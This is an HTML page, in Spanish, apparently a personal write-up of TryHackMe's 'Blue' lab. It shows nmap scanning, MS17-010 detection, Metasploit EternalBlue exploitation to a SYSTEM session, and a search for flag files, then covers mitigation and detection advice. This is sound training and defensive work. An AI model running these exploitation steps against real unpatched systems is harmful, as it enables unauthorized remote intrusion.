@@ -1,0 +1,99 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Blue (TryHackMe): de la detección de MS17-010 a una sesión SYSTEM · pueyoo0</title>
+<meta name="theme-color" content="#0b0b0e">
+<meta name="color-scheme" content="dark">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='12' fill='%230b0b0e'/%3E%3Cpath d='M14 20l16 12-16 12' fill='none' stroke='%23ff2d46' stroke-width='6' stroke-linecap='round' stroke-linejoin='round'/%3E%3Cpath d='M34 46h18' stroke='%23e9e9ef' stroke-width='6' stroke-linecap='round'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&family=Ubuntu+Mono:wght@400;700&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+</head>
+<body class="docpage">
+<header class="nav">
+  <a class="logo" href="../index.html"><span class="p">&gt;_</span> pueyoo0</a>
+  <a class="back" href="../index.html#writeups">← Write-ups</a>
+</header>
+<main class="doc">
+<h1>Blue (TryHackMe): de la detección de MS17-010 a una sesión SYSTEM</h1>
+<p class="meta">Investigación hecha por: Alex Carrascosa Pueyo (@pueyoo0)</p>
+<p class="meta">Estado: parcial. Falta la parte final de la sala (volcar y crackear el hash de un usuario).</p>
+<h2>Introducción</h2>
+<p>Blue es una sala guiada de TryHackMe sobre un Windows antiguo que expone SMB. Sirve para estudiar una cadena completa y corta: descubrir un servicio, comprobar que es vulnerable, explotarlo y revisar qué acceso se obtiene.</p>
+<p>La vulnerabilidad central es MS17-010, conocida como EternalBlue (CVE-2017-0143 según el script de detección utilizado), un fallo en SMBv1 que permite ejecución remota de código sin autenticar. Su interés didáctico es que no hace falta ninguna credencial: basta con alcanzar el puerto 445 de un sistema sin parchear.</p>
+<p>Este documento no debe leerse como una guía general de explotación ni como una prueba de que EternalBlue funcione siempre. Describe una práctica concreta, realizada en un laboratorio autorizado, con sus fallos incluidos. No contiene valores de flags ni hashes.</p>
+<p>El objetivo es explicar:</p>
+<ul><li>cómo se identificó el servicio vulnerable;</li><li>por qué se comprobó la vulnerabilidad antes de explotarla;</li><li>qué ocurrió durante la explotación y qué resultó inestable;</li><li>qué privilegios se obtuvieron y qué implica;</li><li>qué partes de la sala quedan sin documentar;</li><li>cómo se detectaría y se mitigaría este problema.</li></ul>
+<h2>1. Entorno y alcance</h2>
+<div class="tw"><table><thead><tr><th>Elemento</th><th>Valor</th></tr></thead><tbody><tr><td>Plataforma y sala</td><td>TryHackMe, Blue</td></tr><tr><td>Sistema objetivo</td><td>Windows Server 2012 R2 x64, según Metasploit</td></tr><tr><td>Vulnerabilidad</td><td>MS17-010 (EternalBlue) en SMBv1</td></tr><tr><td>Acceso obtenido</td><td>Sesión meterpreter como <code>NT AUTHORITY\SYSTEM</code></td></tr><tr><td>Herramientas</td><td><code>nmap</code>, Metasploit (<code>ms17_010_eternalblue</code>), línea de comandos de Windows</td></tr></tbody></table></div>
+<p>El atacante fue un contenedor de Kali conectado a TryHackMe mediante OpenVPN en TCP, porque la red utilizada bloqueaba UDP. Las direcciones IP de la sala son temporales y cambian cada vez que se reinicia la máquina, por lo que en el texto aparecen como <code>&lt;IP_OBJETIVO&gt;</code> y <code>&lt;IP_ATACANTE&gt;</code>.</p>
+<p>El alcance es una única máquina de práctica. Lo observado no permite extraer conclusiones sobre otros sistemas ni sobre su estado de parcheo.</p>
+<h2>2. Reconocimiento</h2>
+<p>El escaneo se hizo en dos pasos: primero todos los puertos y después la detección de versiones sobre los abiertos.</p>
+<pre><code>nmap -p- --min-rate 1000 -T4 &lt;IP_OBJETIVO&gt;
+nmap -p 135,139,445,3389,5985 -sV &lt;IP_OBJETIVO&gt;</code></pre>
+<div class="tw"><table><thead><tr><th>Puerto</th><th>Servicio</th></tr></thead><tbody><tr><td>135</td><td>RPC de Windows</td></tr><tr><td>139 y 445</td><td>NetBIOS y SMB</td></tr><tr><td>3389</td><td>Escritorio remoto (RDP)</td></tr><tr><td>5985</td><td>WinRM</td></tr><tr><td>49152 y siguientes</td><td>Puertos dinámicos de RPC</td></tr></tbody></table></div>
+<p>Nmap identificó el sistema como "Windows Server 2008 R2 – 2012". Es un rango aproximado y no debe tomarse como versión exacta: la salida de Metasploit, más adelante, apunta a Windows Server 2012 R2.</p>
+<p>Hay tres puertos abiertos por debajo del 1000: 135, 139 y 445. Un servicio SMB en un Windows antiguo es una pista, pero no es una prueba de vulnerabilidad.</p>
+<h2>3. Identificación de la vulnerabilidad</h2>
+<p>En lugar de suponer que el sistema era vulnerable, se comprobó con el script de detección de nmap:</p>
+<pre><code>nmap -sV -p445 --script=smb-vuln-ms17-010 &lt;IP_OBJETIVO&gt;</code></pre>
+<p><img src="thm-blue/img/blue-nmap-ms17-010.png" alt="Resultado del script smb-vuln-ms17-010 de nmap" loading="lazy"></p>
+<p>El script informó <code>State: VULNERABLE</code>, <code>CVE-2017-0143</code> y riesgo alto: ejecución remota de código sin autenticar en SMBv1. Esa es la respuesta a la pregunta de la sala sobre a qué es vulnerable la máquina: <code>ms17-010</code>.</p>
+<p>Esta comprobación tiene valor propio. Confirma la vulnerabilidad sin ejecutar nada dañino, y es la fase que un equipo defensivo también puede automatizar.</p>
+<h2>4. Explotación</h2>
+<p>La explotación se realizó con el módulo de Metasploit correspondiente:</p>
+<pre><code>search eternalblue
+use exploit/windows/smb/ms17_010_eternalblue
+setg RHOSTS &lt;IP_OBJETIVO&gt;
+set LHOST &lt;IP_ATACANTE&gt;      # la IP de la interfaz de VPN (tun0)
+run</code></pre>
+<p><img src="thm-blue/img/blue-metasploit-modulo.png" alt="Módulo ms17_010_eternalblue en Metasploit" loading="lazy"></p>
+<p>Tres observaciones sobre la ejecución:</p>
+<ul><li>el módulo realiza antes una comprobación y confirma <code>The target is vulnerable</code>;</li><li>las líneas <code>INVALID_PARAMETER</code> del final de la salida son habituales en este exploit y no indican por sí solas un fallo;</li><li>EternalBlue no es estable: el primer intento terminó con <code>Exploit completed, but no session was created</code>.</li></ul>
+<p>Ese primer intento fallido no significa que el objetivo no fuese vulnerable. Tras volver a conectar la VPN y repetir el módulo, la sesión se abrió.</p>
+<p><img src="thm-blue/img/blue-exploit-sesion.png" alt="Sesión abierta tras repetir el exploit" loading="lazy"></p>
+<h2>5. Postexplotación</h2>
+<h3>5.1 Sesión y privilegios</h3>
+<pre><code>meterpreter &gt; sysinfo
+meterpreter &gt; getuid          → NT AUTHORITY\SYSTEM
+meterpreter &gt; shell</code></pre>
+<p><img src="thm-blue/img/blue-sysinfo-system.png" alt="Salida de sysinfo y getuid" loading="lazy"></p>
+<p>El exploit entrega SYSTEM directamente, sin una escalada de privilegios posterior. Esto es consecuencia de que la vulnerabilidad se explota en un servicio del propio sistema, no de una cuenta de usuario comprometida.</p>
+<p>La sesión respondía con lentitud, algo atribuible a que la VPN iba por TCP. Fue necesario ampliar el tiempo de espera con <code>sessions -i &lt;id&gt; --timeout &lt;segundos&gt;</code>.</p>
+<h3>5.2 Búsqueda de las flags</h3>
+<p>La sala indica dónde buscar: la raíz del sistema, el lugar donde Windows guarda las contraseñas y una carpeta de documentos de usuario. Se buscaron por nombre:</p>
+<pre><code>dir C:\*flag* /s /b</code></pre>
+<p><img src="thm-blue/img/blue-busqueda-flags.png" alt="Búsqueda de ficheros flag" loading="lazy"></p>
+<div class="tw"><table><thead><tr><th>Flag</th><th>Ubicación</th></tr></thead><tbody><tr><td>1</td><td>Raíz del sistema (<code>C:\</code>)</td></tr><tr><td>2</td><td><code>C:\Windows\System32\config</code>, donde Windows guarda el SAM y las credenciales</td></tr><tr><td>3</td><td>Documentos de un usuario (<code>C:\Users\&lt;usuario&gt;\Documents</code>)</td></tr></tbody></table></div>
+<p>Los ficheros <code>.lnk</code> que aparecen en la búsqueda son accesos directos del historial reciente. No son las flags y no pueden leerse con <code>type</code>.</p>
+<h2>6. Parte pendiente</h2>
+<p>La sala continúa con el volcado de los hashes de los usuarios y el crackeo del de uno de ellos. Esta parte no se ha realizado todavía y se añadirá cuando se haga. Hasta entonces, las conclusiones de este documento se limitan a la fase de acceso inicial.</p>
+<h2>7. Detección y mitigación</h2>
+<p><strong>Mitigación.</strong> Instalar el parche MS17-010 (marzo de 2017) y desactivar SMBv1. Los sistemas sin parchear siguen siendo vulnerables años después de la publicación del boletín.</p>
+<p><strong>Detección.</strong> Pueden resultar relevantes:</p>
+<ul><li>tráfico SMBv1 inusual hacia el puerto 445;</li><li>procesos hijos de <code>lsass.exe</code> o <code>services.exe</code>;</li><li>conexiones salientes inesperadas desde un servidor;</li><li>un escáner de vulnerabilidades, como el propio script de nmap utilizado en esta práctica.</li></ul>
+<p>Ninguno de estos indicadores es concluyente por separado, y esta lista no se contrastó en este laboratorio con telemetría defensiva real.</p>
+<p><strong>Defensa en profundidad.</strong> No exponer el puerto 445 a redes no confiables y segmentar la red.</p>
+<h2>8. Lecciones y límites</h2>
+<p>Lo aprendido:</p>
+<ul><li>no hacen falta credenciales para entrar si existe una vulnerabilidad anterior a la autenticación, como MS17-010;</li><li>conviene comprobar antes de explotar: <code>smb-vuln-ms17-010</code> confirma el problema sin ejecutar nada dañino;</li><li>un servicio recién arrancado no responde enseguida, y es mejor esperar uno o dos minutos antes de escanear;</li><li>si la VPN se queda a medias, la versión TCP del fichero <code>.ovpn</code> puede resolverlo;</li><li><code>dir /s /b</code> con un comodín permite encontrar ficheros sin conocer el nombre exacto.</li></ul>
+<p>Límites del trabajo:</p>
+<ul><li>se trata de una sala guiada, con un objetivo preparado para ser explotado;</li><li>un único intento exitoso no permite estimar la fiabilidad del exploit;</li><li>no se evaluó ninguna medida defensiva;</li><li>la parte de hashes y crackeo está sin realizar.</li></ul>
+<h2>9. Conclusiones</h2>
+<p>Blue muestra una cadena breve y completa: reconocimiento, detección de una vulnerabilidad concreta, explotación y acceso con privilegios máximos. Lo más valioso de la práctica no es el exploit, sino el método: comprobar antes de explotar, interpretar los fallos en lugar de descartarlos y documentar lo que no funcionó a la primera.</p>
+<p>La conclusión más precisa es:</p>
+<blockquote>Un servidor Windows sin el parche MS17-010 y con SMBv1 accesible permitió obtener una sesión como SYSTEM sin credenciales, aunque el exploit no fue fiable en el primer intento. La mitigación es sencilla: parchear y desactivar SMBv1.</blockquote>
+<h2>Referencias</h2>
+<ol><li>Microsoft, boletín de seguridad MS17-010, marzo de 2017.</li><li>NVD, CVE-2017-0143. <a href="https://nvd.nist.gov/vuln/detail/CVE-2017-0143" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2017-0143</a></li></ol>
+</main>
+<footer>
+  <p>Todo lo que practico es en laboratorios propios o plataformas autorizadas.</p>
+  <p class="mono">© <span id="year"></span> pueyoo0</p>
+</footer>
+<script>document.getElementById("year").textContent = new Date().getFullYear()</script>
+</body>
+</html>
